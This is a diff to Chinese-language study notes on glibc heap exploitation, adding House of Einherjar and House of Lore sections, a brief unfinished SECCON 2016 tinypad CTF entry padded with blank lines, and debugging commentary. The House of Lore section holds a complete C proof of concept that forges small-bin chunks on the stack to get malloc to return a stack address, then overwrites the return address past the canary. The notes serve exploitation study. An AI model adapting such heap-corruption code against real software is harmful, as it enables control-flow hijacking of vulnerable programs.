@@ -1475,7 +1475,7 @@ fastbin取出的时候会检查fd指向的堆块的size字段。而现在d指向
 
 之后malloc得到的地址就是size+0x10
 
-## house_of_einherjar
+## House of Einherjar 
 
 使用条件：**单字节越界（off-by-one）**，可以向一块 malloc 分配出的堆块写入一个空字节（null byte）的场景
 
@@ -1568,6 +1568,616 @@ fake_chunk的大小改变了，
 嘶就是堆块重叠，之后的话，伪造堆块（需要注意绕过unlink机制，之后再次申请堆块需要绕过检查），堆溢出修改pre_size的标志位，
 
 之后修改伪造堆块的size,改成计算出来的pre_size,之后的话就可以free,之后再次申请，就可以得到我们伪造堆块的地址，进而修改其内容。
+
+### SECCON 2016 tinypad 
+
+![image-20261207175226064](assets/image-20261207175226064.png)
+
+![image-20261207180110992](assets/image-20261207180110992.png)
+
+
+
+只能添加4个堆块
+
+![image-20261207194944868](assets/image-20261207194944868.png)
+
+这个是堆快添加函数
+
+最大就只是0x100
+
+![image-20261207195310177](assets/image-20261207195310177.png)
+
+这个是编辑函数
+
+![image-20261207203947725](assets/image-20261207203947725.png)
+
+这道题就是size被清零了，所以这个uaf起到的作用就只有泄露libc地址了
+
+![image-20261207210126828](assets/image-20261207210126828.png)
+
+就像是这样，感觉你调试的时候还是需要查看好相关逻辑读取数字状态的，输入0x100只是申请了一个0x20大小的，所以之后的话还是需要
+
+查看定义函数的读取的，之后呢就是在栈上伪造堆块了
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
 
 ## house_of_force（任意地址写）
 
@@ -1954,6 +2564,204 @@ gcc -g -O0 -o 1 1.c
 ![image-20261102104758758](assets/image-20261102104758758.png)
 
 size字段已经修改完成
+
+## house_of_lore
+
+```c
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <stdint.h>
+#include <assert.h>
+
+void jackpot(){ fprintf(stderr, "Nice jump d00d\n"); exit(0); }
+
+int main(int argc, char * argv[]){
+
+
+  intptr_t* stack_buffer_1[4] = {0};
+  intptr_t* stack_buffer_2[3] = {0};
+
+  fprintf(stderr, "\nWelcome to the House of Lore\n");
+  fprintf(stderr, "This is a revisited version that bypass also the hardening check introduced by glibc malloc\n");
+  fprintf(stderr, "This is tested against Ubuntu 16.04.6 - 64bit - glibc-2.23\n\n");
+
+  fprintf(stderr, "Allocating the victim chunk\n");
+  intptr_t *victim = malloc(0x100);
+  fprintf(stderr, "Allocated the first small chunk on the heap at %p\n", victim);
+
+  // victim-WORD_SIZE because we need to remove the header size in order to have the absolute address of the chunk
+  intptr_t *victim_chunk = victim-2;
+
+  fprintf(stderr, "stack_buffer_1 at %p\n", (void*)stack_buffer_1);
+  fprintf(stderr, "stack_buffer_2 at %p\n", (void*)stack_buffer_2);
+
+  fprintf(stderr, "Create a fake chunk on the stack\n");
+  fprintf(stderr, "Set the fwd pointer to the victim_chunk in order to bypass the check of small bin corrupted"
+         "in second to the last malloc, which putting stack address on smallbin list\n");
+  stack_buffer_1[0] = 0;
+  stack_buffer_1[1] = 0;
+  stack_buffer_1[2] = victim_chunk;
+
+  fprintf(stderr, "Set the bk pointer to stack_buffer_2 and set the fwd pointer of stack_buffer_2 to point to stack_buffer_1 "
+         "in order to bypass the check of small bin corrupted in last malloc, which returning pointer to the fake "
+         "chunk on stack");
+  stack_buffer_1[3] = (intptr_t*)stack_buffer_2;
+  stack_buffer_2[2] = (intptr_t*)stack_buffer_1;
+  
+  fprintf(stderr, "Allocating another large chunk in order to avoid consolidating the top chunk with"
+         "the small one during the free()\n");
+  void *p5 = malloc(1000);
+  fprintf(stderr, "Allocated the large chunk on the heap at %p\n", p5);
+
+
+  fprintf(stderr, "Freeing the chunk %p, it will be inserted in the unsorted bin\n", victim);
+  free((void*)victim);
+
+  fprintf(stderr, "\nIn the unsorted bin the victim's fwd and bk pointers are the unsorted bin's header address (libc addresses)\n");
+  fprintf(stderr, "victim->fwd: %p\n", (void *)victim[0]);
+  fprintf(stderr, "victim->bk: %p\n\n", (void *)victim[1]);
+
+  fprintf(stderr, "Now performing a malloc that can't be handled by the UnsortedBin, nor the small bin\n");
+  fprintf(stderr, "This means that the chunk %p will be inserted in front of the SmallBin\n", victim);
+
+  void *p2 = malloc(1200);
+  fprintf(stderr, "The chunk that can't be handled by the unsorted bin, nor the SmallBin has been allocated to %p\n", p2);
+
+  fprintf(stderr, "The victim chunk has been sorted and its fwd and bk pointers updated\n");
+  fprintf(stderr, "victim->fwd: %p\n", (void *)victim[0]);
+  fprintf(stderr, "victim->bk: %p\n\n", (void *)victim[1]);
+
+  //------------VULNERABILITY-----------
+
+  fprintf(stderr, "Now emulating a vulnerability that can overwrite the victim->bk pointer\n");
+
+  victim[1] = (intptr_t)stack_buffer_1; // victim->bk is pointing to stack
+
+  //------------------------------------
+
+  fprintf(stderr, "Now allocating a chunk with size equal to the first one freed\n");
+  fprintf(stderr, "This should return the overwritten victim chunk and set the bin->bk to the injected victim->bk pointer\n");
+
+  void *p3 = malloc(0x100);
+
+
+  fprintf(stderr, "This last malloc should trick the glibc malloc to return a chunk at the position injected in bin->bk\n");
+  char *p4 = malloc(0x100);
+  fprintf(stderr, "p4 = malloc(0x100)\n");
+
+  fprintf(stderr, "\nThe fwd pointer of stack_buffer_2 has changed after the last malloc to %p\n",
+         stack_buffer_2[2]);
+
+  fprintf(stderr, "\np4 is %p and should be on the stack!\n", p4); // this chunk will be allocated on stack
+  intptr_t sc = (intptr_t)jackpot; // Emulating our in-memory shellcode
+  long offset = (long)__builtin_frame_address(0) - (long)p4;
+  memcpy((p4+offset+8), &sc, 8); // This bypasses stack-smash detection since it jumps over the canary
+
+  // sanity check
+  assert((long)__builtin_return_address(0) == (long)jackpot);
+}
+```
+
+好像就是关键就是在smallbin中伪造堆块，成为链尾，之后的话申请获得任意地址
+
+可是需要通过检查，取出的时候需要检查，取出的时候需要检查其后面的fd指针，指向的必须是将要取出的堆块
+
+可是，大于0x80的首先都是会首先进入unsoretdBin，进入smallbin是发生在下一次的malloc
+
+先进先出
+
+源码里摘块就三步：
+
+```c
+victim = last(bin);          // = bin->bk，链尾
+bck = victim->bk;            // 前驱
+if (bck->fd != victim) error("smallbin double linked list corrupted");
+bin->bk = bck;
+bck->fd = bin;
+```
+
+行吧，调吧
+
+![image-20261204110523422](assets/image-20261204110523422.png)
+
+这是首先将栈上的数据设置成0了
+
+![image-20261204110753664](assets/image-20261204110753664.png)
+
+这是申请了一个0x100的堆块
+
+![image-20261204111057083](assets/image-20261204111057083.png)
+
+之后又设置一个指针，指向的是申请堆块的头部
+
+![image-20261204111459432](assets/image-20261204111459432.png)
+
+这是两个栈数组里面
+
+然后在栈上创建fake_chunk
+
+![image-20261204111921675](assets/image-20261204111921675.png)
+
+首先创建的三个内容，其中fd指针指向的是申请的堆块头部
+
+![image-20261204112441222](assets/image-20261204112441222.png)
+
+互相指，这样确实可以通过检查
+
+![image-20261204112652487](assets/image-20261204112652487.png)
+
+可是目前这个堆块里面什么内容都没有，甚至指针也没那啥，接下来就直接申请一个大堆块来触发吗？
+
+哦，不是，只是为了防止与top_chunk合并
+
+![image-20261204113031450](assets/image-20261204113031450.png)
+
+![image-20261204113346507](assets/image-20261204113346507.png)
+
+这是将一开始那个申请的并且是伪造的堆块也指向的堆块释放了
+
+接下来申请一个超过unsorted_bin中的堆块，使得unsoretdbin中的堆块进入smallbin
+
+![image-20261204114149284](assets/image-20261204114149284.png)
+
+这是顺便把其fd和bk指针更新了
+
+接下来修改其bk指针为伪造堆块地址
+
+![image-20261204114522467](assets/image-20261204114522467.png)
+
+也就是那个bk链已经是我们伪造的了
+
+接下来连续取两次就可以把fake_chunk1取出来
+
+取一次
+
+![image-20261204114757049](assets/image-20261204114757049.png)
+
+取第二次
+
+<img src="assets/image-20261204115941138.png" alt="image-20261204115941138" style="zoom: 150%;" />
+
+![image-20261204120414341](assets/image-20261204120414341.png)
+
+![image-20261204120909587](assets/image-20261204120909587.png)
+
+这个就是取出的堆块
+
+之后的话其实就是相当于在栈上获得了相关的地址，其实之后如果有，好像就是有栈溢出，自己控制相关的输入内容，就可以到达返回地址，等主函数结束之后，额，是不是修改的是。
+
+![image-20261204163303027](assets/image-20261204163303027.png)
+
+可以看到返回地址确实是改成了jackpot
+
+## 
+
+
+
+
+
+
 
 ## House of orange
 
